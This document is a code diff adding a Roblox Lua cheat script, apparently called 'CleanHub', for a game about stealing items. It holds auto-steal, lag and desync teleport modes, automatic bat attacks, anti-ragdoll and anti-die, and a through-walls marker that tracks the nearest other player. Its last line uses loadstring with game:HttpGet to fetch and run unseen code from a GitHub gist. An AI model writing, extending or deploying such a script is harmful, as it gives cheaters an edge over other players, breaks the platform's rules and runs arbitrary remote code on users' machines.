+        updateTpBatButtonWithAntiDie(false)
+    end
+
+    if autoBatV2Enabled then
+        if autoBatV2SetVisual then autoBatV2SetVisual(true) end
+        if batV2FloatingButton then
+            local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+            if btnFrame then paintFloatingBtn(btnFrame, true) end
+        end
+    else
+        if autoBatV2SetVisual then autoBatV2SetVisual(false) end
+        if batV2FloatingButton then
+            local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+            if btnFrame then paintFloatingBtn(btnFrame, false) end
+        end
+    end
+
+    if neonWeatherEnabled then
+        applyNeonWeather()
+        if setNeonWeatherVisual then setNeonWeatherVisual(true) end
+    else
+        restoreLightingState()
+        if setNeonWeatherVisual then setNeonWeatherVisual(false) end
+    end
+
+    if stretchEnabled then
+        enableStretch()
+        if _G.stretchToggleSetter then _G.stretchToggleSetter(true) end
+    else
+        if _G.stretchToggleSetter then _G.stretchToggleSetter(false) end
+    end
+
+    if setFovVisual then setFovVisual(fovEnabled) end
+    if fovSliderSet then fovSliderSet(fovValue) end
+
+    if mobSetAutoBat then mobSetAutoBat(autoBatEnabled) end
+    if mobSetAutoLeft then mobSetAutoLeft(autoLeftEnabled) end
+    if mobSetAutoRight then mobSetAutoRight(autoRightEnabled) end
+    if mobSetCarry then mobSetCarry(speedMode) end
+    if mobSetLagger1 then mobSetLagger1(laggerToggled) end
+    if mobSetLagger2 then mobSetLagger2(laggerCarryToggled) end
+
+    if bodyLockEnabled and bodyLockSetVisual then
+        if _blSuppressCount == 0 then
+            bodyLockSetVisual(true)
+            startBodyLock()
+        else
+            bodyLockSetVisual(false)
+        end
+    end
+
+    if MinecraftBatSetVisual then MinecraftBatSetVisual(minecraftBatSkinEnabled) end
+    if MinecraftBatColorSelector then MinecraftBatColorSelector.Text = minecraftBatSkinColorMode end
+    if minecraftBatSkinEnabled then
+        MinecraftBatSkin.State.enabled = true
+        pcall(MinecraftBatSkin.Apply)
+    end
+
+    updateProgressBarVisibility()
+    startEnemySpeed()
+
+    toggleLockUI(uiLocked)
+
+    pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+    if outfitSelectorLabel then
+        outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
+    end
+
+    if backgroundImage then
+        applyBackground(backgroundIndex)
+    end
+    if contentPages and contentPages["Visual"] then
+        local vPage = contentPages["Visual"]
+        for _, child in ipairs(vPage:GetChildren()) do
+            if child:IsA("Frame") and child:FindFirstChild("BackgroundPreview") then
+                local prevFrame = child.BackgroundPreview
+                local previewImage = prevFrame:FindFirstChild("PreviewImage")
+                local previewPlaceholder = prevFrame:FindFirstChild("PreviewPlaceholder")
+                local cfg = BACKGROUND_IMAGES[backgroundIndex]
+                if previewImage then
+                    if cfg and cfg.id and cfg.id ~= "" then
+                        previewImage.Image = cfg.id
+                        if previewPlaceholder then previewPlaceholder.Visible = false end
+                    else
+                        previewImage.Image = ""
+                        if previewPlaceholder then previewPlaceholder.Visible = true end
+                    end
+                end
+                break
+            end
+        end
+    end
+
+    if MobilePanel then
+        local container = MobilePanel:FindFirstChild("FloatingPanel")
+        if container then
+            if savedMobilePanelPos then
+                container.Position = UDim2.new(
+                    savedMobilePanelPos.XScale or 0,
+                    savedMobilePanelPos.XOffset or 10,
+                    savedMobilePanelPos.YScale or 0,
+                    savedMobilePanelPos.YOffset or 0
+                )
+            end
+            local btnCont = container:FindFirstChild("ButtonsContainer")
+            if btnCont then
+                for _, btn in ipairs(btnCont:GetChildren()) do
+                    if btn:IsA("TextButton") then
+                        local sp = savedButtonPositions and savedButtonPositions[btn.Name]
+                        if sp then
+                            btn.Position = UDim2.new(0, sp.X or 0, 0, sp.Y or 0)
+                        end
+                    end
+                end
+            end
+        end
+    end
+
+    if tpBatFloatingButton and tpBatFloatingPos then
+        local bf = tpBatFloatingButton:FindFirstChild("Frame")
+        if bf then
+            bf.Position = UDim2.new(
+                tpBatFloatingPos.XScale or 0.5,
+                tpBatFloatingPos.XOffset or 20,
+                tpBatFloatingPos.YScale or 0,
+                tpBatFloatingPos.YOffset or 10
+            )
+        end
+    end
+
+    if batV2FloatingButton and batV2FloatingPos then
+        local bf = batV2FloatingButton:FindFirstChild("Frame")
+        if bf then
+            bf.Position = UDim2.new(
+                batV2FloatingPos.XScale or 0.5,
+                batV2FloatingPos.XOffset or -50,
+                batV2FloatingPos.YScale or 0,
+                batV2FloatingPos.YOffset or 10
+            )
+        end
+    end
+
+    if instaResetFloatingButton and instaResetFloatingPos then
+        local bf = instaResetFloatingButton:FindFirstChild("Frame")
+        if bf then
+            bf.Position = UDim2.new(
+                instaResetFloatingPos.XScale or 0.5,
+                instaResetFloatingPos.XOffset or 90,
+                instaResetFloatingPos.YScale or 0,
+                instaResetFloatingPos.YOffset or 10
+            )
+        end
+    end
+end
+
+CleanHubAutoTPDown = false
+CleanHubAutoTPDownHeight = 20
+CleanHubShowE01Warning = false
+CleanHubAutoTPLastAt = 0
+CleanHubE01StartedAt = nil
+CleanHubE01Gui = nil
+
+RunService.Heartbeat:Connect(function()
+    if not CleanHubAutoTPDown then return end
+    local CleanHubCharacter = LP.Character
+    local CleanHubRoot = CleanHubCharacter and CleanHubCharacter:FindFirstChild("HumanoidRootPart")
+    local CleanHubHumanoid = CleanHubCharacter and CleanHubCharacter:FindFirstChildOfClass("Humanoid")
+    if CleanHubRoot and CleanHubHumanoid and CleanHubHumanoid.FloorMaterial == Enum.Material.Air and CleanHubRoot.Position.Y >= CleanHubAutoTPDownHeight and tick() - CleanHubAutoTPLastAt >= 0.35 then
+        CleanHubAutoTPLastAt = tick()
+        doTpDown()
+    end
+end)
+
+local function CleanHubIsCarrying()
+    local CleanHubCharacter = LP.Character
+    if not CleanHubCharacter then return false end
+    for _, CleanHubChild in ipairs(CleanHubCharacter:GetChildren()) do
+        local CleanHubName = CleanHubChild.Name:lower()
+        if CleanHubName:find("brain", 1, true) or CleanHubName:find("animal", 1, true) or CleanHubName:find("carry", 1, true) or CleanHubName:find("steal", 1, true) then return true end
+    end
+    local CleanHubHumanoid = CleanHubCharacter:FindFirstChildOfClass("Humanoid")
+    return CleanHubHumanoid and CleanHubHumanoid.WalkSpeed > 0 and CleanHubHumanoid.WalkSpeed <= 25 and CleanHubHumanoid.WalkSpeed ~= 16
+end
+
+RunService.Heartbeat:Connect(function()
+    if not CleanHubShowE01Warning or not CleanHubIsCarrying() then
+        if CleanHubE01Gui then CleanHubE01Gui.Enabled = false end
+        CleanHubE01StartedAt = nil
+        return
+    end
+    CleanHubE01StartedAt = CleanHubE01StartedAt or tick()
+    local CleanHubProgress = math.clamp((tick() - CleanHubE01StartedAt) / 2.6, 0, 1)
+    if not CleanHubE01Gui then
+        CleanHubE01Gui = Instance.new("ScreenGui")
+        CleanHubE01Gui.Name = "CleanHubE01Warning"
+        CleanHubE01Gui.ResetOnSpawn = false
+        CleanHubE01Gui.IgnoreGuiInset = true
+        CleanHubE01Gui.Parent = LP:WaitForChild("PlayerGui")
+        local CleanHubBar = Instance.new("Frame", CleanHubE01Gui)
+        CleanHubBar.Name = "Bar"
+        CleanHubBar.AnchorPoint = Vector2.new(.5, 0)
+        CleanHubBar.Position = UDim2.new(.5, 0, 0, 18)
+        CleanHubBar.Size = UDim2.new(0, 300, 0, 36)
+        CleanHubBar.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+        CleanHubBar.BackgroundTransparency = .34
+        CleanHubBar.BorderSizePixel = 0
+        CleanHubBar.ClipsDescendants = true
+        Instance.new("UICorner", CleanHubBar).CornerRadius = UDim.new(1, 0)
+        local CleanHubTrack = Instance.new("Frame", CleanHubBar)
+        CleanHubTrack.Name = "Track"
+        CleanHubTrack.Position = UDim2.new(0, 3, 0, 3)
+        CleanHubTrack.Size = UDim2.new(1, -6, 1, -6)
+        CleanHubTrack.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+        CleanHubTrack.BackgroundTransparency = .48
+        CleanHubTrack.BorderSizePixel = 0
+        CleanHubTrack.ClipsDescendants = true
+        Instance.new("UICorner", CleanHubTrack).CornerRadius = UDim.new(1, 0)
+        local CleanHubFill = Instance.new("Frame", CleanHubTrack)
+        CleanHubFill.Name = "Fill"
+        CleanHubFill.Size = UDim2.new(0, 0, 1, 0)
+        CleanHubFill.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+        CleanHubFill.BackgroundTransparency = .48
+        CleanHubFill.BorderSizePixel = 0
+        Instance.new("UICorner", CleanHubFill).CornerRadius = UDim.new(1, 0)
+        local CleanHubLabel = Instance.new("TextLabel", CleanHubBar)
+        CleanHubLabel.Name = "Label"
+        CleanHubLabel.Size = UDim2.new(1, -16, 1, 0)
+        CleanHubLabel.Position = UDim2.new(0, 8, 0, 0)
+        CleanHubLabel.BackgroundTransparency = 1
+        CleanHubLabel.Font = Enum.Font.GothamBlack
+        CleanHubLabel.TextSize = 14
+        CleanHubLabel.TextStrokeTransparency = .18
+        CleanHubLabel.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+        CleanHubLabel.ZIndex = 2
+    end
+    CleanHubE01Gui.Enabled = true
+    local CleanHubFinished = CleanHubProgress >= 1
+    CleanHubE01Gui.Bar.Label.Text = CleanHubFinished and "STEAL" or "DONT STEAL"
+    CleanHubE01Gui.Bar.Label.TextColor3 = CleanHubFinished and Color3.fromRGB(85, 255, 125) or Color3.fromRGB(255, 75, 85)
+    CleanHubE01Gui.Bar.Track.Fill.Size = UDim2.new(CleanHubProgress, 0, 1, 0)
+end)
+
+buildGui()
+
+MobilePanel = createMobilePanel()
+tpBatFloatingButton = createTpBatFloatingButton()
+batV2FloatingButton = createBatV2FloatingButton()
+instaResetFloatingButton = createInstaResetFloatingButton()
+
+-- ═══════════════════════════════════════════════════════════════════════════
+-- LAST POSITION MARKER
+-- ═══════════════════════════════════════════════════════════════════════════
+local LastPosMarker = (function()
+    local LPM_Players    = game:GetService("Players")
+    local LPM_RunService = game:GetService("RunService")
+    local LPM_Workspace  = game:GetService("Workspace")
+    local LPM_LP         = LPM_Players.LocalPlayer
+
+    local COLOR_MARKER           = Color3.fromRGB(180, 180, 190)
+    local COLOR_MARKER_GLOW      = Color3.fromRGB(170, 170, 180)
+    local COLOR_OUTLINE          = Color3.fromRGB(230, 230, 235)
+    local COLOR_TEXT             = Color3.fromRGB(230, 230, 235)
+    local COLOR_TEXT_STROKE      = Color3.fromRGB(30, 30, 35)
+    local COLOR_HANDLE_ADORNMENT = Color3.fromRGB(200, 200, 210)
+
+    local LPM_MIN_X, LPM_MAX_X = -536.2, -422
+    local LPM_MIN_Y, LPM_MAX_Y = -10, 75
+    local LPM_MIN_Z, LPM_MAX_Z = -71.8, 192.9
+
+    local MARKER_GROUND_Y = -7
+    local LOOKBACK        = 0.2
+    local INTERVAL        = 1 / 60
+
+    local state = {
+        marker          = nil,
+        markerLocked    = false,
+        markerTarget    = nil,
+        samples         = {},
+        conn            = nil,
+        acc             = 0,
+    }
+
+    local function finiteVector(v)
+        return v ~= nil
+            and v.X == v.X and v.Y == v.Y and v.Z == v.Z
+            and math.abs(v.X) < 1e7
+            and math.abs(v.Y) < 1e7
+            and math.abs(v.Z) < 1e7
+    end
+
+    local function isInsideMap(pos)
+        if not pos then return false end
+        return pos.X >= LPM_MIN_X and pos.X <= LPM_MAX_X
+           and pos.Y >= LPM_MIN_Y and pos.Y <= LPM_MAX_Y
+           and pos.Z >= LPM_MIN_Z and pos.Z <= LPM_MAX_Z
+    end
+
+    local function getSnapshotBeforeExit(sample, now)
+        if not sample or not sample.history or #sample.history == 0 then return nil end
+        local cutoff  = now - LOOKBACK
+        local picked  = nil
+        for _, entry in ipairs(sample.history) do
+            if entry.time <= cutoff then picked = entry else break end
+        end
+        return picked or sample.history[1]
+    end
+
+    local function clearLastTargetMarker()
+        state.markerLocked = false
+        local m = state.marker
+        if not m then return end
+        pcall(function()
+            m.Transparency = 1
+            local sph = m:FindFirstChild("AlwaysOnTopSphere")
+            if sph then sph.Visible = false end
+            local hl = m:FindFirstChild("LastPositionHighlight")
+            if hl then hl.Enabled = false end
+            local bb = m:FindFirstChild("LastPositionLabel")
+            if bb then bb.Enabled = false end
+        end)
+    end
+
+    local function updateLastTargetMarker(targetCFrame)
+        if state.markerLocked then return end
+        if not targetCFrame or not isInsideMap(targetCFrame.Position) then return end
+
+        local groundCFrame = CFrame.new(
+            targetCFrame.Position.X,
+            MARKER_GROUND_Y,
+            targetCFrame.Position.Z
+        ) * targetCFrame.Rotation
+
+        local marker = state.marker
+        if not marker or not marker.Parent then
+            marker = Instance.new("Part")
+            marker.Name            = "CleanHubLastPosition"
+            marker.Shape           = Enum.PartType.Ball
+            marker.Size            = Vector3.new(3, 3, 3)
+            marker.Color           = COLOR_MARKER
+            marker.Material        = Enum.Material.Neon
+            marker.Anchored        = true
+            marker.CanCollide      = false
+            marker.CanTouch        = false
+            marker.CanQuery        = false
+            marker.CastShadow      = false
+            marker.Parent          = LPM_Workspace
+
+            local sphere = Instance.new("SphereHandleAdornment")
+            sphere.Name        = "AlwaysOnTopSphere"
+            sphere.Adornee     = marker
+            sphere.Radius      = 1.55
+            sphere.Color3      = COLOR_HANDLE_ADORNMENT
+            sphere.Transparency= 0.05
+            sphere.AlwaysOnTop = true
+            sphere.Visible     = true
+            sphere.ZIndex      = 10
+            sphere.Parent      = marker
+
+            local hl = Instance.new("Highlight")
+            hl.Name                = "LastPositionHighlight"
+            hl.Adornee             = marker
+            hl.FillColor           = COLOR_MARKER
+            hl.FillTransparency    = 0.15
+            hl.OutlineColor        = COLOR_OUTLINE
+            hl.OutlineTransparency = 0
+            hl.DepthMode           = Enum.HighlightDepthMode.AlwaysOnTop
+            hl.Enabled             = true
+            hl.Parent              = marker
+
+            local bb = Instance.new("BillboardGui")
+            bb.Name        = "LastPositionLabel"
+            bb.Size        = UDim2.new(0, 110, 0, 20)
+            bb.StudsOffset = Vector3.new(0, 2.1, 0)
+            bb.AlwaysOnTop = true
+            bb.Adornee     = marker
+            bb.Parent      = marker
+
+            local label = Instance.new("TextLabel")
+            label.Size                   = UDim2.fromScale(1, 1)
+            label.BackgroundTransparency = 1
+            label.Text                   = "ultima posicion"
+            label.TextColor3             = COLOR_TEXT
+            label.TextStrokeColor3       = COLOR_TEXT_STROKE
+            label.TextStrokeTransparency = 0.25
+            label.TextSize               = 11
+            label.Font                   = Enum.Font.GothamMedium
+            label.Parent                 = bb
+
+            state.marker = marker
+        end
+
+        marker.Transparency = 0
+        local sph = marker:FindFirstChild("AlwaysOnTopSphere"); if sph then sph.Visible = true end
+        local hl  = marker:FindFirstChild("LastPositionHighlight"); if hl  then hl.Enabled = true end
+        local bb  = marker:FindFirstChild("LastPositionLabel");     if bb  then bb.Enabled = true end
+        marker.CFrame = groundCFrame
+        state.markerLocked = true
+    end
+
+    local function targetAlive(player, myRoot)
+        if not player or player.Parent ~= LPM_Players or not player.Character then return false end
+        local r = player.Character:FindFirstChild("HumanoidRootPart")
+        local h = player.Character:FindFirstChildOfClass("Humanoid")
+        if not r or not h or h.Health <= 0 or not finiteVector(r.Position) then return false end
+        return isInsideMap(r.Position)
+    end
+
+    local function monitorLastTarget()
+        local myChar = LPM_LP.Character
+        local myRoot = myChar and myChar:FindFirstChild("HumanoidRootPart")
+        if not myRoot then return end
+
+        local tracked = state.markerTarget
+        if tracked and tracked.Parent == LPM_Players then
+            local tChar = tracked.Character
+            local tRoot = tChar and tChar:FindFirstChild("HumanoidRootPart")
+            local tHum  = tChar and tChar:FindFirstChildOfClass("Humanoid")
+            local sample = state.samples[tracked] or {}
+            state.samples[tracked] = sample
+
+            if tRoot and tHum and tHum.Health > 0 and finiteVector(tRoot.Position) then
+                if isInsideMap(tRoot.Position) then
+                    local now = tick()
+                    if state.markerLocked then sample.history = {} end
+                    sample.history = sample.history or {}
+                    table.insert(sample.history, {
+                        time         = now,
+                        safePosition = tRoot.Position,
+                        safeCFrame   = tRoot.CFrame,
+                    })
+                    while sample.history[1] and now - sample.history[1].time > (LOOKBACK + 0.25) do
+                        table.remove(sample.history, 1)
+                    end
+                    sample.safePosition = tRoot.Position
+                    sample.safeCFrame   = tRoot.CFrame
+                    clearLastTargetMarker()
+                else
+                    local snap = getSnapshotBeforeExit(sample, tick())
+                    updateLastTargetMarker((snap and snap.safeCFrame) or sample.safeCFrame)
+                end
+            end
+
+            if (tHum and tHum.Health <= 0)
+               or (not tRoot and not sample.safeCFrame) then
+                state.markerTarget = nil
+                clearLastTargetMarker()
+            else
+                return
+            end
+        end
+
+        local closest, closestDist = nil, math.huge
+        for _, p in ipairs(LPM_Players:GetPlayers()) do
+            if p ~= LPM_LP and targetAlive(p, myRoot) then
+                local r = p.Character:FindFirstChild("HumanoidRootPart")
+                local d = (r.Position - myRoot.Position).Magnitude
+                if d < closestDist then closest, closestDist = p, d end
+            end
+        end
+
+        if closest then
+            state.markerTarget = closest
+            local r = closest.Character:FindFirstChild("HumanoidRootPart")
+            state.samples[closest] = {
+                safePosition = r.Position,
+                safeCFrame   = r.CFrame,
+                history      = { { time = tick(), safePosition = r.Position, safeCFrame = r.CFrame } },
+            }
+        end
+    end
+
+    local api = {}
+
+    function api.GetMarkerCFrame()
+        local m = state.marker
+        if state.markerLocked and m and m.Parent and m.Transparency < 1 then
+            local tracked = state.markerTarget
+            local tRoot = tracked and tracked.Character and tracked.Character:FindFirstChild("HumanoidRootPart")
+            if tRoot and isInsideMap(tRoot.Position) then
+                clearLastTargetMarker()
+                return nil
+            end
+            return m.CFrame
+        end
+        return nil
+    end
+
+    function api.ForceMarker(player, fallbackCFrame)
+        if player and player.Parent == LPM_Players then state.markerTarget = player end
+        local sample = player and state.samples[player]
+        local snap   = getSnapshotBeforeExit(sample, tick())
+        local remembered = (snap and snap.safeCFrame) or (sample and sample.safeCFrame)
+        if not remembered and fallbackCFrame and isInsideMap(fallbackCFrame.Position) then
+            remembered = fallbackCFrame
+        end
+        if remembered then updateLastTargetMarker(remembered) end
+        return api.GetMarkerCFrame()
+    end
+
+    function api.SetTarget(player)
+        if player and player ~= LPM_LP and player.Parent == LPM_Players then
+            state.markerTarget = player
+        end
+    end
+
+    function api.Clear()
+        state.markerTarget = nil
+        clearLastTargetMarker()
+    end
+
+    function api.Destroy()
+        api.Stop()
+        if state.marker and state.marker.Parent then
+            pcall(function() state.marker:Destroy() end)
+        end
+        state.marker = nil
+    end
+
+    function api.Start()
+        if state.conn then return state.conn end
+        state.conn = LPM_RunService.Heartbeat:Connect(function(dt)
+            state.acc = state.acc + (dt or 0)
+            if state.acc < INTERVAL then return end
+            state.acc = state.acc % INTERVAL
+            monitorLastTarget()
+        end)
+        return state.conn
+    end
+
+    function api.Stop()
+        if state.conn then
+            state.conn:Disconnect()
+            state.conn = nil
+        end
+    end
+
+    api.IsInsideMap = isInsideMap
+    return api
+end)()
+
+_G.CleanHubLastPosMarker = LastPosMarker
+LastPosMarker.Start()
+
+if loadAllSettings() then
+    updateUIFromLoaded()
+end
+
+if useCarrySystem then
+    CarrySystem:start()
+    CarrySystem.speedToggled = speedMode
+    if laggerCarryToggled then
+        CarrySystem:setLaggerMode(2)
+    elseif laggerToggled then
+        CarrySystem:setLaggerMode(1)
+    else
+        CarrySystem:setLaggerMode(0)
+    end
+    CarrySystem:setSoftStealEnabled(true)
+end
+
+if LP.Character then
+    task.wait(0.1)
+    if waitForCharReady(LP.Character, 5) then
+        setupMovementAndIndicators(LP.Character)
+        if currentAnimPack ~= "Off" then
+            startAnimPack(currentAnimPack)
+        end
+        pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+        if katanaSkinEnabled then
+            task.wait(0.6)
+            pcall(function() KatanaSkin.ApplySkin("KATANA") end)
+        end
+        if minecraftBatSkinEnabled then
+            task.wait(0.6)
+            pcall(function() MinecraftBatSkin.Apply() end)
+        end
+    end
+end
+
+local _respawnQueue = 0
+LP.CharacterAdded:Connect(function(char)
+    _respawnQueue = _respawnQueue + 1
+    local myId = _respawnQueue
+
+    if stealConnection then stealConnection:Disconnect(); stealConnection = nil end
+    isStealing = false
+    stopAutoLeft()
+    stopAutoRight()
+    stopBatCounter()
+    stopBatCounterV2()
+    stopMedusaCounter()
+    if not _tpBatUnwalkForced then stopUnwalk() end
+    stopDropBrainrot()
+    if autoBatEnabled then disableAutoBat() end
+    if batDesyncTpEnabled then stopBatDesyncTp() end
+    if autoBatV2Enabled then disableBatV2() end
+    if bodyLockEnabled then stopBodyLock() end
+
+    local deadline = _tick() + 5
+    while (not char.Parent) or (not char:FindFirstChild("HumanoidRootPart"))
+          or (not char:FindFirstChildOfClass("Humanoid")) do
+        if _tick() > deadline then return end
+        if myId ~= _respawnQueue then return end
+        task.wait(0.05)
+    end
+
+    _hookedVelParts = {}
+    local _hrpRespawn = _setupVelChecked(char)
+    _hookVelHRP(_hrpRespawn)
+
+    setupMovementAndIndicators(char)
+
+    if antiRagdollMode == "v1" then AntiRagdollV1.start()
+    elseif antiRagdollMode == "v2" then startAntiRagdollV2() end
+
+    if AntiDieModule.enabled then task.defer(function() activateOnCharacter(char) end) end
+    if CONFIG.AUTO_STEAL_ENABLED then pcall(startAutoSteal) end
+    if batDesyncTpEnabled then task.defer(startBatDesyncTp) end
+    if autoBatV2Enabled then task.defer(enableBatV2) end
+    if bodyLockEnabled and _blSuppressCount == 0 then startBodyLock() end
+
+    if medusaCounterEnabled then
+        setupMedusaCounter(char)
+        if setMedusaVisual then setMedusaVisual(true) end
+    else
+        stopMedusaCounter()
+        if setMedusaVisual then setMedusaVisual(false) end
+    end
+
+    if batCounterEnabled then startBatCounter() end
+    if batCounterV2Enabled then startBatCounterV2() end
+    if unwalkEnabled and not _tpBatUnwalkForced then startUnwalk() end
+
+    if currentAnimPack ~= "Off" then
+        task.wait(0.3)
+        startAnimPack(currentAnimPack)
+    end
+
+    updateProgressBarVisibility()
+    refreshSpeedModeLabel()
+
+    pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+    if outfitSelectorLabel then
+        outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
+    end
+
+    if katanaSkinEnabled then
+        task.wait(1)
+        pcall(function() KatanaSkin.ApplySkin("KATANA") end)
+    end
+    if minecraftBatSkinEnabled then
+        task.wait(0.6)
+        pcall(function() MinecraftBatSkin.Apply() end)
+    end
+end)
+
+local lastLaggerToggle = 0
+local LAGGER_COOLDOWN = 0.3
+
+UIS.InputBegan:Connect(function(input, gpe)
+    if _anyKeyListening then return end
+    if input.UserInputType == Enum.UserInputType.Keyboard then
+        if gpe or UIS:GetFocusedTextBox() then return end
+    elseif not isGamepadInput(input) then
+        return
+    end
+    if not isBindableInput(input) then return end
+
+    local kc = input.KeyCode
+    if not kc then return end
+
+    if kbMatch(KB.LaggerMode, kc) then
+        if _tick() - lastLaggerToggle >= LAGGER_COOLDOWN then
+            lastLaggerToggle = _tick()
+            toggleLaggerCycle()
+        end
+        return
+    end
+    if kbMatch(KB.CarryToggle, kc) then toggleCarryMode(); return end
+    if kbMatch(KB.DropBrainrot, kc) then
+        if not dropActive then
+            if dropBrainrotSetVisual then dropBrainrotSetVisual(true) end
+            executeDropWithToggle(dropBrainrotSetVisual)
+        end
+        return
+    end
+    if kbMatch(KB.TPFloor, kc) then doTpDown(); return end
+    if kbMatch(KB.InstaReset, kc) then
+        if _G.InstaReset and _G.InstaReset.Trigger then
+            _G.InstaReset.Trigger()
+        end
+        return
+    end
+    if kbMatch(KB.AutoLeft, kc) then
+        autoLeftEnabled = not autoLeftEnabled
+        if autoLeftEnabled then startAutoLeft() else stopAutoLeft() end
+        if autoLeftSetVisual then autoLeftSetVisual(autoLeftEnabled) end
+        if mobSetAutoLeft then mobSetAutoLeft(autoLeftEnabled) end
+        return
+    end
+    if kbMatch(KB.AutoRight, kc) then
+        autoRightEnabled = not autoRightEnabled
+        if autoRightEnabled then startAutoRight() else stopAutoRight() end
+        if autoRightSetVisual then autoRightSetVisual(autoRightEnabled) end
+        if mobSetAutoRight then mobSetAutoRight(autoRightEnabled) end
+        return
+    end
+    if kbMatch(KB.AutoBat, kc) then
+        if not autoBatEnabled then
+            enableAutoBat()
+            if autoBatSetVisual then autoBatSetVisual(true) end
+            if mobSetAutoBat then mobSetAutoBat(true) end
+        else
+            disableAutoBat()
+            if autoBatSetVisual then autoBatSetVisual(false) end
+            if mobSetAutoBat then mobSetAutoBat(false) end
+        end
+        return
+    end
+    if kbMatch(KB.TPBat, kc) then
+        toggleBatDesyncTp()
+        if batDesyncTpSetVisual then batDesyncTpSetVisual(batDesyncTpEnabled) end
+        return
+    end
+    if kbMatch(KB.BatV2, kc) then
+        toggleBatV2()
+        if autoBatV2SetVisual then autoBatV2SetVisual(autoBatV2Enabled) end
+        if batV2FloatingButton then
+            local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+            if btnFrame then paintFloatingBtn(btnFrame, autoBatV2Enabled) end
+        end
+        return
+    end
+    if kbMatch(KB.GuiHide, kc) then
+        if main then
+            if main.Visible then hideGui() else showGui() end
+        end
+        return
+    end
+end)
+
+loadstring(game:HttpGet("https://gist.githubusercontent.com/xd-myscript/0fd9a7148a6ec426e593a6ce7136c850/raw/80dd6241b7c9e9d63c0cc8f0b8b5f42c0dd3dd46/Clean%20hub.lua"))()
